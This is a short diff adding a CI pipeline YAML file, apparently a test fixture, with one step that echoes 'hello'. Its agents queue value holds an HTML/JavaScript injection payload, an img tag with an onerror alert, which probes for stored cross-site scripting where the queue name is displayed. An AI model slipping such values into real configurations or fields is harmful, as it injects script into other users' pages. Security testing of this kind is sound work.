@@ -1,0 +1,6 @@
+name: "AMR F021 plain"
+steps:
+  - label: "hello"
+    command: "echo hello"
+    agents:
+      queue: 'linux<img src=x onerror=alert(document.domain)>'
